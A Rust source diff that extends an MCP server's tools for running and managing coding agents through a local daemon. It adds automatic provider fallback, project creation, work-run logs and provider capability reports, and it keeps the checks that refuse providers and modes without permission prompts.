@@ -1,7 +1,7 @@
-//! `agents_*`, `agent_*`, `workspace*`, `files_list`, `file_read`, `terminal_*`,
-//! `script*`, `schedule*`, `permissions_list`: Lucina Agents, the owner's coding
-//! agents on nezopt (lucina-agentd), through secretary-server `/v1/agents/*`
-//! (docs/design/agents-api.md).
+//! `agents_*`, `agent_*`, `workspace*`, `project_create`, `work_*`, `files_list`,
+//! `file_read`, `terminal_*`, `script*`, `schedule*`, `permissions_list`: Lucina
+//! Agents, the owner's coding agents on nezopt (lucina-agentd), through
+//! secretary-server `/v1/agents/*` (docs/design/agents-api.md).
 //!
 //! Scope `agents`, separate from `write` (docs/design/agents.md, "Security requirements"):
 //!
@@ -14,6 +14,14 @@
 //!   mode the provider marks dangerous (Claude `bypassPermissions`, Codex
 //!   `full-access`), and refuses providers that have no permission prompts at all. So
 //!   an MCP-started run can't get past the owner's permission answers.
+//! - `agent_run`'s provider is optional: `"auto"` (agentd's own order, the free Qoder
+//!   first and the local Qwen `lucinacode` as its fallback) is the default and `"qwen"`
+//!   is that alias. A mode is checked against the provider that runs it, so with `"auto"`
+//!   none is forwarded at all.
+//! - `agents_providers` reads agentd's `/capabilities` (or `/providers` when the daemon
+//!   has no such route): live availability, lanes, hosts and limits. `project_create`
+//!   bootstraps a new repository with its own worktree (`POST /projects/init`),
+//!   `work_logs` reads a work run's log, and `work_start` stays on the free lanes.
 //! - Delegation depth is at most [`MAX_DEPTH`], as in lucina-delegate: a caller at that
 //!   depth (a token handed to an agent run) cannot start agents or add schedules. Runs
 //!   are labelled with their depth, token and caller. On top of that each token has a
@@ -51,6 +59,7 @@ use serde::Deserialize;
 use serde_json::{json, Value};
 
 use crate::backend::{seg, BackendError};
+use crate::config::Config;
 use crate::scope::{Caller, CallerKind};
 use crate::store::{rfc3339, sha256_hex, unix_now};
 use crate::tools::{ToolError, Tools};
@@ -73,10 +82,31 @@ pub const LABEL_ORIGIN: &str = "lucina.origin";
 pub const LABEL_CALLER: &str = "lucina.mcp-caller";
 pub const LABEL_TOKEN: &str = "lucina.mcp-token";
 pub const LABEL_DEPTH: &str = "lucina.delegation-depth";
+/// Labels agentd sets on the run it starts: queued (with its position), fallen back
+/// from another provider, and run with browser research.
+pub const LABEL_QUEUED: &str = "lucina.queued";
+pub const LABEL_QUEUE_POSITION: &str = "lucina.queue-position";
+pub const LABEL_FALLBACK: &str = "lucina.fallback-from";
+pub const LABEL_BROWSER: &str = "lucina.browser";
 
 /// Providers that run without any permission prompt (ZCode's headless CLI is
 /// always yolo, Pi has no permission system), so an MCP run can't use them.
 const UNSUPERVISED: [&str; 2] = ["zcode", "pi"];
+
+/// What `agent_run` runs when the caller names no provider: agentd resolves it, the
+/// free Qoder first and the local Qwen as the fallback ([`AUTO_ORDER`]).
+const AUTO_PROVIDER: &str = "auto";
+/// The provider `"qwen"` names: the local Qwen CLI.
+const QWEN_PROVIDER: &str = "lucinacode";
+/// The order agentd resolves `"auto"` in, when `/capabilities` does not say.
+const AUTO_ORDER: &str = "qoder -> lucinacode";
+/// The provider alias `/capabilities` does not spell out.
+const DEFAULT_ALIASES: &str = "qwen -> lucinacode";
+/// The lanes `work_start` may start: the free qoder lane, the daemon's own free
+/// choice, and the local Qwen lane (one run at a time). A paid lane is never offered.
+const WORK_LANES: [&str; 3] = ["qoder", "auto", "qwen"];
+/// The project groups `project_create` may start a project in (agentd's allowlist).
+const PROJECT_GROUPS: [&str; 9] = ["Personal", "Work", "University", "AI", "Homelab", "Startup", "Lucina", "Games", "Commissioned"];
 
 const PHASE5: &str = "Terminals and workspace scripts arrive with Lucina Agents phase 5; this tool is not available yet.";
 const PHASE6_SCHEDULES: &str = "Agent schedules arrive with Lucina Agents phase 6; this tool is not available yet.";
@@ -107,8 +137,9 @@ pub struct ListArgs {
 pub struct RunArgs {
     /// The task for the coding agent, in words (up to 50000 characters).
     pub prompt: String,
-    /// Provider id: claude, codex, opencode, cursor, copilot or qoder (agents_usage lists them). qoder is the free one. zcode and pi are not available from the MCP.
-    pub provider: String,
+    /// Provider id: "auto" (default: Qoder free first, automatic fallback to local Qwen/lucinacode), "qoder" (free), "qwen" (alias for local Qwen "lucinacode"), "lucinacode", "codex", "claude", "opencode", "cursor", "copilot", "mistral", "vibe". Call agents_providers first to inspect live availability. zcode and pi are not available from the MCP.
+    #[serde(default)]
+    pub provider: Option<String>,
     /// Model id for that provider, e.g. claude-opus-5-5 or gpt-6.1-sol (default: the provider's). qoder only runs its free model (efficient); a paid model is refused.
     #[serde(default)]
     pub model: Option<String>,
@@ -124,6 +155,12 @@ pub struct RunArgs {
     /// Permission mode, e.g. plan, default, acceptEdits (Claude) or read-only, auto (Codex). Modes that skip permission prompts are refused.
     #[serde(default)]
     pub mode: Option<String>,
+    /// Browser research: read-only lucina-browser tools (LucinaNet on tetris) that cite each page's URL and title. Default false.
+    #[serde(default)]
+    pub browser: Option<bool>,
+    /// How often to retry a failing provider before falling back to the next one (0-3, default 0).
+    #[serde(default)]
+    pub max_retries: Option<u8>,
     /// Extra labels (up to 8; keys a-z, 0-9, '.', '_', '-', not starting with lucina. or paseo.).
     #[serde(default)]
     pub labels: Option<BTreeMap<String, String>>,
@@ -167,6 +204,17 @@ pub struct LogsArgs {
     pub tail: Option<u32>,
 }
 
+/// Arguments of `work_logs`: the log of a delegated work job.
+#[derive(Debug, Deserialize, JsonSchema)]
+#[serde(deny_unknown_fields)]
+pub struct WorkLogsArgs {
+    /// The work job's id, as work_list and work_start show it.
+    pub job_id: String,
+    /// Only the last N lines; default 200, max 1000.
+    #[serde(default)]
+    pub tail: Option<u32>,
+}
+
 /// Arguments of `agent_wait`.
 #[derive(Debug, Deserialize, JsonSchema)]
 #[serde(deny_unknown_fields)]
@@ -199,6 +247,9 @@ pub struct WorkspacesArgs {
     /// Only workspaces whose project, title, branch or directory contains this.
     #[serde(default)]
     pub q: Option<String>,
+    /// Also list workspaces whose directory is gone from nezopt (default false: hidden).
+    #[serde(default)]
+    pub include_missing: Option<bool>,
 }
 
 /// Arguments of `workspace_create`.
@@ -219,6 +270,29 @@ pub struct WorkspaceCreateArgs {
     /// The task you will give the first agent: the title and branch are named after it.
     #[serde(default)]
     pub prompt: Option<String>,
+}
+
+/// Arguments of `project_create`: a brand-new repository, and its own worktree.
+#[derive(Debug, Deserialize, JsonSchema)]
+#[serde(deny_unknown_fields)]
+pub struct ProjectCreateArgs {
+    /// The project's name, in words, e.g. "Quant Literature" (1-80 characters).
+    pub name: String,
+    /// The owner's project group (default Personal): Personal, Work, University, AI, Homelab, Startup, Lucina, Games, Commissioned.
+    #[serde(default)]
+    pub group: Option<String>,
+    /// What the project is for, shown to the owner (up to 4000 characters).
+    #[serde(default)]
+    pub description: Option<String>,
+    /// Create the first isolated worktree as well (default true).
+    #[serde(default)]
+    pub create_workspace: Option<bool>,
+    /// The first worktree's branch and name (default work-initial).
+    #[serde(default)]
+    pub workspace_branch: Option<String>,
+    /// When a project of that name exists: "error" (default) or "reuse".
+    #[serde(default)]
+    pub if_exists: Option<String>,
 }
 
 /// Arguments of `workspace_diff`.
@@ -499,6 +573,9 @@ pub struct WorkStartArgs {
     /// Host to run on: nezopt (default), surya or s20.
     #[serde(default)]
     pub host: Option<String>,
+    /// The scheduler lane: "qoder" (default, the free one), "auto" (the daemon's own choice, free providers only) or "qwen" (the local Qwen lane, one run at a time). A paid lane is refused.
+    #[serde(default)]
+    pub lane: Option<String>,
     /// build (it compiles or tests, default) or light (reading, reports, small edits).
     #[serde(default)]
     pub cost: Option<WorkCost>,
@@ -770,14 +847,50 @@ fn rel_path(s: &str) -> Result<String, ToolError> {
 fn provider_id(s: &str) -> Result<&str, ToolError> {
     let s = s.trim();
     if !word(s, 32, b"-") || !s.starts_with(|c: char| c.is_ascii_lowercase()) {
-        return Err(bad("`provider` is a provider id such as claude, codex, opencode, cursor, copilot or qoder"));
+        return Err(bad("`provider` is a provider id such as qoder, lucinacode, claude, codex, opencode, cursor or copilot"));
     }
     if UNSUPERVISED.contains(&s) {
         return Err(bad(format!(
-            "{s} runs without permission prompts, so it can't be started from the MCP. Use claude, codex, opencode, cursor, copilot or qoder."
+            "{s} runs without permission prompts, so it can't be started from the MCP. Use qoder (the free one), lucinacode (the local Qwen), claude, codex, opencode, cursor or copilot, or leave `provider` out for \"auto\"."
         )));
     }
     Ok(s)
+}
+
+/// The provider `agent_run` runs: `"auto"` when the caller names none (agentd resolves
+/// it, the free Qoder first with the local Qwen as the fallback), `"qwen"` as the alias
+/// for that local Qwen, and anything else [`provider_id`] checks against the daemon.
+fn run_provider(asked: Option<&str>) -> Result<String, ToolError> {
+    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or(AUTO_PROVIDER);
+    if s == AUTO_PROVIDER {
+        return Ok(AUTO_PROVIDER.to_owned());
+    }
+    if s == "qwen" {
+        return Ok(QWEN_PROVIDER.to_owned());
+    }
+    provider_id(s).map(str::to_owned)
+}
+
+/// The lane `work_start` runs on (default the free qoder lane). Only the free lanes:
+/// a paid one is refused here as agentd refuses it.
+fn work_lane(asked: Option<&str>) -> Result<String, ToolError> {
+    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or("qoder");
+    match WORK_LANES.iter().find(|l| l.eq_ignore_ascii_case(s)) {
+        Some(l) => Ok((*l).to_owned()),
+        None => Err(bad(format!(
+            "`lane` is one of {} (qoder is the free one). A paid lane is the owner's.",
+            WORK_LANES.join(", ")
+        ))),
+    }
+}
+
+/// The project group `project_create` starts a project in (default Personal).
+fn project_group(asked: Option<&str>) -> Result<String, ToolError> {
+    let s = asked.map(str::trim).filter(|s| !s.is_empty()).unwrap_or("Personal");
+    match PROJECT_GROUPS.iter().find(|g| g.eq_ignore_ascii_case(s)) {
+        Some(g) => Ok((*g).to_owned()),
+        None => Err(bad(format!("`group` is one of: {}.", PROJECT_GROUPS.join(", ")))),
+    }
 }
 
 /// The caller's labels, checked, plus the ones only this module sets.
@@ -927,6 +1040,57 @@ fn provider_model(v: &Value) -> String {
     }
 }
 
+/// The first non-empty string among `v`'s paths (`"a/b"` walks two keys), or `""`.
+/// A path that does not lead anywhere reads as an absent field, so an older daemon
+/// simply leaves a line out.
+fn first_str(v: &Value, paths: &[&str]) -> String {
+    for p in paths {
+        let mut cur = v;
+        let mut object = true;
+        for k in p.split('/') {
+            object = cur.is_object();
+            if !object {
+                break;
+            }
+            cur = &cur[k];
+        }
+        if object {
+            if let Some(s) = cur.as_str().filter(|s| !s.is_empty()) {
+                return s.to_owned();
+            }
+        }
+    }
+    String::new()
+}
+
+/// Where a run sits in agentd's queue: its `queuePosition`, or the label agentd
+/// spells the same thing with.
+fn queue_position(v: &Value) -> Option<u64> {
+    v["queuePosition"]
+        .as_u64()
+        .or_else(|| v["labels"][LABEL_QUEUE_POSITION].as_str().and_then(|s| s.parse().ok()))
+}
+
+/// What agentd's own labels say about a run: queued (with its position), fallen back
+/// from another provider, browser research on.
+fn label_notes(v: &Value) -> Vec<String> {
+    let labels = &v["labels"];
+    let mut out: Vec<String> = Vec::new();
+    if labels[LABEL_QUEUED].as_str() == Some("true") {
+        out.push(match queue_position(v) {
+            Some(p) => format!("queued (#{p})"),
+            None => "queued".to_owned(),
+        });
+    }
+    if let Some(from) = labels[LABEL_FALLBACK].as_str().filter(|f| !f.is_empty()) {
+        out.push(format!("fallback from {from}"));
+    }
+    if labels[LABEL_BROWSER].as_str() == Some("true") {
+        out.push("browser research".to_owned());
+    }
+    out
+}
+
 /// One agent line for lists.
 fn item_line(v: &Value) -> String {
     let mut out = format!(
@@ -941,6 +1105,10 @@ fn item_line(v: &Value) -> String {
     }
     if v["requiresAttention"] == true {
         out.push_str(&format!(", needs attention: {}", v["attentionReason"].as_str().unwrap_or("yes")));
+    }
+    let notes = label_notes(v);
+    if !notes.is_empty() {
+        out.push_str(&format!(" · {}", notes.join(" · ")));
     }
     out.push_str(&format!(" · {} · updated {}", str_of(v, "cwd"), str_of(v, "updatedAt")));
     if let Some(c) = v["labels"][LABEL_CALLER].as_str() {
@@ -1024,6 +1192,9 @@ fn snapshot_text(v: &Value) -> String {
         str_of(v, "status"),
         str_of(v, "cwd"),
     );
+    for n in label_notes(v) {
+        out.push_str(&format!("{n}\n"));
+    }
     if let Some(w) = v["workspaceId"].as_str() {
         out.push_str(&format!("workspace: {w}\n"));
     }
@@ -1080,6 +1251,9 @@ fn workspace_line(w: &Value) -> String {
         out.push_str(&format!(" from {}", b.trim_start_matches("refs/heads/")));
     }
     out.push_str(&format!(" · {}", str_of(w, "cwd")));
+    if w["cwdExists"].as_bool() == Some(false) {
+        out.push_str(" · [missing on disk]");
+    }
     if let Some(s) = w["setup"]["status"].as_str().filter(|s| *s != "none") {
         out.push_str(&format!(" · setup {s}"));
     }
@@ -1528,6 +1702,12 @@ fn work_text(j: &Value) -> String {
     }
     out.push_str(&detail.join(" · "));
     out.push('\n');
+    if let Some(p) = queue_position(j) {
+        out.push_str(&format!("queued #{p} (agentd runs the queue in order).\n"));
+    }
+    if let Some(l) = j["logPath"].as_str().filter(|l| !l.is_empty()) {
+        out.push_str(&format!("log {l} (work_logs shows its tail).\n"));
+    }
     for a in j["attempts"].as_array().into_iter().flatten().rev().take(3) {
         out.push_str(&format!(
             "  attempt: {} · {}{}\n",
@@ -1662,6 +1842,17 @@ impl Tools<'_> {
 
     async fn apost(&self, path: &str, body: &Value) -> Result<Value, ToolError> {
         self.areq(Method::POST, path, &[], Some(body), CALL_TIMEOUT).await.map_err(refusal)
+    }
+
+    /// The daemon's capability report: `GET /capabilities`, or `GET /providers`
+    /// wrapped the same way when the daemon is older and has no such route.
+    async fn capabilities(&self) -> Result<Value, ToolError> {
+        match self.areq(Method::GET, "/capabilities", &[], None, CALL_TIMEOUT).await {
+            Ok(v) if v.is_object() => Ok(v),
+            Ok(v) => Ok(json!({"providers": v})),
+            Err(e) if route_missing(&e, "") => self.aget("/providers", &[]).map(|p| json!({"providers": p})),
+            Err(e) => Err(refusal(e)),
+        }
     }
 
     /// Waits up to `secs` in slices, reporting progress between them.
@@ -1804,7 +1995,7 @@ impl Tools<'_> {
                 let a: RunArgs = parse(args)?;
                 may_delegate(c)?;
                 let prompt = text("prompt", &a.prompt, MAX_PROMPT_CHARS)?;
-                let provider = provider_id(&a.provider)?.to_owned();
+                let provider = run_provider(a.provider.as_deref())?;
                 let model = a.model.as_deref().map(str::trim).filter(|m| !m.is_empty());
                 if model.is_some_and(|m| !word(m, 80, b"._:/-")) {
                     return Err(bad("`model` is a model id such as claude-opus-5-5"));
@@ -1813,16 +2004,33 @@ impl Tools<'_> {
                 if mode.is_some_and(|m| !word(m, 40, b"_-")) {
                     return Err(bad("`mode` is a permission mode id such as plan, default or acceptEdits"));
                 }
+                let browser = a.browser == Some(true);
+                let retries = a.max_retries.unwrap_or(0);
+                if retries > 3 {
+                    return Err(bad("`max_retries` is 0-3"));
+                }
                 let title = opt_text("title", a.title.as_deref(), 120)?;
                 let workspace = a.workspace_id.as_deref().map(workspace_ref).transpose()?;
                 let cwd = a.cwd.as_deref().map(|p| abs_path("cwd", p)).transpose()?;
                 if workspace.is_none() && cwd.is_none() {
                     return Err(bad(
-                        "Say where it works: `workspace_id` (create a worktree with workspace_create) or an absolute `cwd`.",
+                        "Say where it works: `workspace_id` (create a worktree with workspace_create or project_create) or an absolute `cwd`.",
                     ));
                 }
                 let labels = run_labels(c, a.labels)?;
-                let mode = self.safe_mode(&provider, mode).await?;
+                // A mode is checked against the one provider that runs it. With "auto"
+                // there is no such provider until agentd resolves it, so none is
+                // forwarded: it picks a mode that keeps permission prompts.
+                let mode = if provider == AUTO_PROVIDER {
+                    if let Some(m) = mode {
+                        return Err(bad(format!(
+                            "Mode {m:?} cannot be checked when `provider` is \"auto\", since agentd resolves the provider itself. Leave `mode` out, or name the provider (qoder, qwen, claude, …) and the mode is checked against its own."
+                        )));
+                    }
+                    None
+                } else {
+                    self.safe_mode(&provider, mode).await?
+                };
                 let running = self
                     .items(false)
                     .await?
@@ -1859,6 +2067,12 @@ impl Tools<'_> {
                 for (k, v) in optional.into_iter().filter_map(|(k, v)| v.map(|v| (k, v))) {
                     body[k] = json!(v);
                 }
+                if browser {
+                    body["browser"] = json!(true);
+                }
+                if retries > 0 {
+                    body["maxRetries"] = json!(retries);
+                }
                 let snap = match self.apost("", &body).await {
                     Ok(s) => s,
                     Err(e) => {
@@ -1878,8 +2092,18 @@ impl Tools<'_> {
                     mode.map(|m| format!(", mode {m}")).unwrap_or_default(),
                     str_of(&snap, "cwd"),
                 );
+                for n in run_notes(&snap) {
+                    out.push('\n');
+                    out.push_str(&n);
+                }
                 let secs = wait_secs(a.wait_seconds, 30);
-                if secs > 0 {
+                if snap["labels"][LABEL_QUEUED].as_str() == Some("true") {
+                    // A queued run has nothing to answer yet, so waiting would only
+                    // spend the call: agent_inspect, agent_wait and agent_logs poll it.
+                    out.push_str(&format!(
+                        " It waits in agentd's queue: poll it with agent_inspect, agent_wait or agent_logs (agent_id \"{id}\"), or start the next task."
+                    ));
+                } else if secs > 0 {
                     let w = self.wait_agent(&id, secs, tick).await?;
                     out.push(' ');
                     out.push_str(&wait_text(&w, secs));
@@ -1959,12 +2183,21 @@ impl Tools<'_> {
             }
             "workspaces_list" => {
                 let a: WorkspacesArgs = parse(args)?;
-                let v = self.aget("/workspaces", &[]).await?;
+                let include_missing = a.include_missing == Some(true);
+                let mut query: Vec<(&str, String)> = Vec::new();
+                if !include_missing {
+                    query.push(("existing", "true".to_owned()));
+                }
+                let v = self.aget("/workspaces", &query).await?;
                 let q = a.q.as_deref().map(|q| q.trim().to_lowercase()).filter(|q| !q.is_empty());
-                let list: Vec<&Value> = v["workspaces"]
-                    .as_array()
-                    .into_iter()
-                    .flatten()
+                let all: Vec<&Value> = v["workspaces"].as_array().into_iter().flatten().collect();
+                let gone = all.iter().filter(|w| w["cwdExists"].as_bool() == Some(false)).count();
+                // An older daemon ignores `?existing=true`, so the gone directories are
+                // filtered here too.
+                let list: Vec<&Value> = all
+                    .iter()
+                    .copied()
+                    .filter(|w| include_missing || w["cwdExists"].as_bool() != Some(false))
                     .filter(|w| {
                         q.as_deref().is_none_or(|q| {
                             ["projectDisplayName", "title", "name", "branch", "cwd"]
@@ -1974,12 +2207,21 @@ impl Tools<'_> {
                     })
                     .collect();
                 if list.is_empty() {
-                    return Ok(Outcome::text("No workspaces. workspace_create makes a worktree for a repository.".into()));
+                    return Ok(Outcome::text(if include_missing {
+                        "No workspaces. project_create starts a new project with its own worktree, workspace_create makes one for a repository.".into()
+                    } else {
+                        "No workspaces whose directory is still on disk. include_missing=true also lists the ones agentd no longer finds.".into()
+                    }));
                 }
                 let mut out = format!("{} workspace(s):\n", list.len());
                 for w in list {
                     out.push_str(&workspace_line(w));
                     out.push('\n');
+                }
+                if !include_missing && gone > 0 {
+                    out.push_str(&format!(
+                        "{gone} workspace(s) whose directory is gone are hidden; include_missing=true lists them.\n"
+                    ));
                 }
                 Ok(Outcome::text(clip(&out)))
             }
@@ -2014,6 +2256,41 @@ impl Tools<'_> {
                 }
                 out.push_str(&format!("Start an agent in it with agent_run and workspace_id \"{id}\"."));
                 Ok(Outcome { text: out, target: Some(id) })
+            }
+            "project_create" => {
+                let a: ProjectCreateArgs = parse(args)?;
+                may_delegate(c)?;
+                let name = text("name", &a.name, 80)?;
+                let group = project_group(a.group.as_deref())?;
+                let description = opt_text("description", a.description.as_deref(), 4000)?;
+                let branch = match a.workspace_branch.as_deref().map(str::trim).filter(|b| !b.is_empty()) {
+                    Some(b) if !word(b, 60, b"-") || b.bytes().any(|ch| ch.is_ascii_uppercase()) => {
+                        return Err(bad("`workspace_branch` is a-z, 0-9 and '-', up to 60"));
+                    }
+                    Some(b) => b.to_owned(),
+                    None => "work-initial".to_owned(),
+                };
+                let if_exists = match a.if_exists.as_deref().map(str::trim).filter(|s| !s.is_empty()) {
+                    None | Some("error") => "error",
+                    Some("reuse") => "reuse",
+                    Some(other) => return Err(bad(format!("`if_exists` is \"error\" or \"reuse\", not {other:?}"))),
+                };
+                let mut body = json!({
+                    "name": name,
+                    "group": group,
+                    "createWorkspace": a.create_workspace.unwrap_or(true),
+                    "workspaceBranch": branch,
+                    "ifExists": if_exists,
+                });
+                if let Some(d) = description {
+                    body["description"] = json!(d);
+                }
+                let v = self.apost("/projects/init", &body).await?;
+                let id = first_str(&v, &["projectId", "project/projectId", "project/id", "id"]);
+                Ok(Outcome {
+                    text: clip(&project_text(&v)),
+                    target: if id.is_empty() { None } else { Some(id) },
+                })
             }
             "workspace_diff" => {
                 let a: DiffArgs = parse(args)?;
@@ -2085,11 +2362,25 @@ impl Tools<'_> {
                 out.push_str(OWNER_ANSWERS);
                 Ok(Outcome::text(clip(&out)))
             }
+            "agents_providers" => {
+                let _: NoArgs = parse(args)?;
+                let v = self.capabilities().await?;
+                Ok(Outcome::text(clip(&capabilities_text(&v, &self.app.cfg))))
+            }
             "agents_usage" => {
                 let _: NoArgs = parse(args)?;
                 let agents = self.aget("", &[]).await?;
-                let providers = self.aget("/providers", &[]).await?;
-                let mut out = usage_text(&agents, &providers);
+                // The live availability and limits: `/capabilities`, or `/providers`
+                // wrapped the same way when the daemon is older.
+                let caps = self.capabilities().await?;
+                let providers = caps["providers"].as_array().cloned().unwrap_or_default();
+                let mut out = usage_text(&agents, &Value::Array(providers));
+                out.push_str(&availability_text(&caps));
+                out.push_str(&limits_text(&caps, &self.app.cfg));
+                // The queue's depth, from agentd's own list (left out when it has none).
+                if let Ok(w) = self.areq(Method::GET, "/work", &[], None, CALL_TIMEOUT).await {
+                    out.push_str(&queue_text(&w));
+                }
                 // Schedules, from agentd's `/usage` (phase 6; left out on an older daemon).
                 if let Ok(u) = self.areq(Method::GET, "/usage", &[], None, CALL_TIMEOUT).await {
                     let n = |k: &str| u["schedules"][k].as_u64().unwrap_or(0);
@@ -2373,7 +2664,8 @@ impl Tools<'_> {
                 );
                 Ok(Outcome { text: clip(&out), target: Some(str_of(w, "workspaceId").to_owned()) })
             }
-            // Work runs: the free qoder lane only, in a worktree agentd manages.
+            // Work runs: a free lane only (qoder, auto or qwen), in a worktree agentd
+            // manages, and never a verify command.
             "work_start" => {
                 let a: WorkStartArgs = parse(args)?;
                 may_delegate(c)?;
@@ -2391,6 +2683,7 @@ impl Tools<'_> {
                         "Say which worktree it works in: `workspace_id` (workspaces_list, workspace_create) or an absolute `workspace`.",
                     )),
                 };
+                let lane = work_lane(a.lane.as_deref())?;
                 let cfg = &self.app.cfg;
                 if !self.app.agents.reserve(&c.id, cfg.agents_runs_per_hour) {
                     return Err(bad(format!(
@@ -2403,7 +2696,7 @@ impl Tools<'_> {
                     "change": change,
                     "spec": spec,
                     "workspace": workspace,
-                    "lane": "qoder",
+                    "lane": lane,
                 });
                 if let Some(h) = a.host.as_deref().map(str::trim).filter(|h| !h.is_empty()) {
                     if !word(h, 32, b"-_") || h.bytes().any(|ch| ch.is_ascii_uppercase()) {
@@ -2429,10 +2722,14 @@ impl Tools<'_> {
                     }
                 };
                 let id = str_of(&job, "id").to_owned();
+                let lane_note = match lane.as_str() {
+                    "qoder" => " on the free qoder lane",
+                    "qwen" => " on the local Qwen lane, one run at a time",
+                    _ => " on the lane agentd picked, free providers only",
+                };
                 Ok(Outcome {
                     text: clip(&format!(
-                        "Started the qoder run {} on the free lane. agentd narrows every MCP run: no verify command, no chain, only a worktree it manages. work_wait follows it, work_show gives its detail.\n{}",
-                        id,
+                        "Started the {lane} run {id}{lane_note}. agentd narrows every MCP run: no verify command, no chain, only a worktree it manages. work_wait follows it, work_show gives its detail, work_logs reads its log.\n{}",
                         work_text(&job)
                     )),
                     target: Some(id),
@@ -2458,6 +2755,31 @@ impl Tools<'_> {
                 let id = work_ref(&a.job_id)?;
                 let v = self.aget(&format!("/work/{}", seg(&id)), &[]).await?;
                 Ok(Outcome { text: clip(&work_text(&v)), target: Some(id) })
+            }
+            "work_logs" => {
+                let a: WorkLogsArgs = parse(args)?;
+                let id = work_ref(&a.job_id)?;
+                let tail = a.tail.unwrap_or(200).clamp(1, 1000);
+                let q = [("tail", tail.to_string())];
+                let v = match self
+                    .areq(Method::GET, &format!("/work/{}/logs", seg(&id)), &q, None, CALL_TIMEOUT)
+                    .await
+                {
+                    Ok(v) => v,
+                    // An older daemon keeps no per-run log route: the run itself says where its log is.
+                    Err(e) if route_missing(&e, "WORK_NOT_FOUND") => {
+                        let j = self.aget(&format!("/work/{}", seg(&id)), &[]).await?;
+                        return Ok(Outcome {
+                            text: format!(
+                                "This daemon has no log route for a work run yet; work_show gives its state:\n{}",
+                                work_text(&j)
+                            ),
+                            target: Some(id),
+                        });
+                    }
+                    Err(e) => return Err(refusal(e)),
+                };
+                Ok(Outcome { text: work_logs_text(&v, tail), target: Some(id) })
             }
             "work_wait" => {
                 let a: WorkWaitArgs = parse(args)?;
@@ -2513,6 +2835,365 @@ fn usage_text(agents: &Value, providers: &Value) -> String {
         .map(|id| if UNSUPERVISED.contains(&id) { format!("{id} (not from the MCP)") } else { id.to_owned() })
         .collect();
     out.push_str(&format!("Providers: {}.\n", ids.join(", ")));
+    out
+}
+
+/// The aliases `/capabilities` reports: `{"qwen": "lucinacode"}`, a list of them, or
+/// [`DEFAULT_ALIASES`] when the daemon does not spell them out.
+fn alias_text(v: &Value) -> String {
+    if let Some(o) = v["aliases"].as_object().filter(|o| !o.is_empty()) {
+        let a: Vec<String> = o
+            .iter()
+            .map(|(k, val)| format!("{k} -> {}", val.as_str().unwrap_or("?")))
+            .collect();
+        return a.join(", ");
+    }
+    let a: Vec<String> = v["aliases"]
+        .as_array()
+        .into_iter()
+        .flatten()
+        .filter_map(|e| {
+            let from = first_str(e, &["alias", "from", "name"]);
+            let to = first_str(e, &["provider", "to", "id"]);
+            (!from.is_empty() && !to.is_empty()).then(|| format!("{from} -> {to}"))
+        })
+        .collect();
+    if a.is_empty() {
+        DEFAULT_ALIASES.to_owned()
+    } else {
+        a.join(", ")
+    }
+}
+
+/// One provider, as `agents_providers` lists it: its id, label, the availability
+/// agentd reports right now, whether the MCP may use it, where its executable is and
+/// how many runs it takes at once.
+fn provider_line(p: &Value) -> String {
+    let id = str_of(p, "id").to_owned();
+    let mut out = format!("- {id}");
+    if let Some(l) = p["label"].as_str().filter(|l| !l.is_empty()) {
+        out.push_str(&format!(" · {l}"));
+    }
+    let status = first_str(p, &["availabilityStatus", "availability", "status"]);
+    if !status.is_empty() {
+        out.push_str(&format!(" · {status}"));
+    }
+    if UNSUPERVISED.contains(&id.as_str()) {
+        out.push_str(" · not from the MCP: it has no permission prompts");
+        return out;
+    }
+    if let Some(mcp) = p["mcpSupported"].as_bool() {
+        out.push_str(&format!(" · MCP {}", if mcp { "yes" } else { "no" }));
+    }
+    if let Some(e) = p["executablePath"].as_str().filter(|e| !e.is_empty()) {
+        out.push_str(&format!(" · {e}"));
+    }
+    let active = p["active"].as_u64().or_else(|| p["running"].as_u64());
+    let max = p["maxConcurrent"].as_u64().or_else(|| p["max"].as_u64());
+    match (active, max) {
+        (Some(a), Some(m)) => out.push_str(&format!(" · {a}/{m} at once")),
+        (Some(a), None) => out.push_str(&format!(" · {a} running")),
+        _ => {}
+    }
+    let model = first_str(p, &["model", "defaultModelId"]);
+    if !model.is_empty() {
+        out.push_str(&format!(" · model {model}"));
+    }
+    let b = &p["breaker"];
+    if matches!(b["state"].as_str(), Some("open") | Some("half-open")) {
+        out.push_str(&format!(" · breaker {}", str_of(b, "state")));
+        if let Some(s) = b["since"].as_str().filter(|s| !s.is_empty()) {
+            out.push_str(&format!(" since {s}"));
+        }
+        if let Some(u) = b["until"].as_str().filter(|u| !u.is_empty()) {
+            out.push_str(&format!(" until {u}"));
+        }
+        if let Some(d) = b["detail"].as_str().filter(|d| !d.is_empty()) {
+            out.push_str(&format!(" ({})", oneline(d, 160)));
+        }
+    }
+    out
+}
+
+/// One scheduler lane. A lane is what a work run waits for, not a provider you talk to.
+fn lane_line(l: &Value) -> String {
+    let mut out = format!("- {}", str_of(l, "id"));
+    let model = first_str(l, &["model", "defaultModelId"]);
+    if !model.is_empty() {
+        out.push_str(&format!(" · model {model}"));
+    }
+    if let Some(e) = l["exclusive"].as_bool() {
+        out.push_str(&format!(" · {}", if e { "exclusive, one run at a time" } else { "shared" }));
+    }
+    let st = first_str(l, &["status", "state"]);
+    if !st.is_empty() {
+        out.push_str(&format!(" · {st}"));
+    }
+    if let Some(ms) = l["cooldownMs"].as_u64() {
+        out.push_str(&format!(" · cooldown {} s", ms / 1000));
+    } else if let Some(s) = l["cooldownSecs"].as_u64() {
+        out.push_str(&format!(" · cooldown {s} s"));
+    }
+    out
+}
+
+/// One host work can run on (nezopt, surya, s20).
+fn host_line(h: &Value) -> String {
+    let mut out = format!("- {}", first_str(h, &["name", "host", "id"]));
+    match h["online"].as_bool().or_else(|| h["up"].as_bool()) {
+        Some(true) => out.push_str(" · online"),
+        Some(false) => out.push_str(" · offline"),
+        None => {
+            let s = first_str(h, &["state", "status"]);
+            if !s.is_empty() {
+                out.push_str(&format!(" · {s}"));
+            }
+        }
+    }
+    if let Some(r) = h["runs"].as_u64() {
+        out.push_str(&format!(" · {r} run(s)"));
+        if let Some(m) = h["maxRuns"].as_u64() {
+            out.push_str(&format!(" of {m}"));
+        }
+    }
+    let tools = join_ids(&h["tools"]);
+    if !tools.is_empty() {
+        out.push_str(&format!(" · tools {tools}"));
+    }
+    out
+}
+
+/// The concurrency and rate limits: this server's per-token budget, then the
+/// daemon's own (whatever `/capabilities` reports).
+fn limits_text(v: &Value, cfg: &Config) -> String {
+    let mut out = format!(
+        "Limits: this connection may have {} agents running and start {} runs per hour.\n",
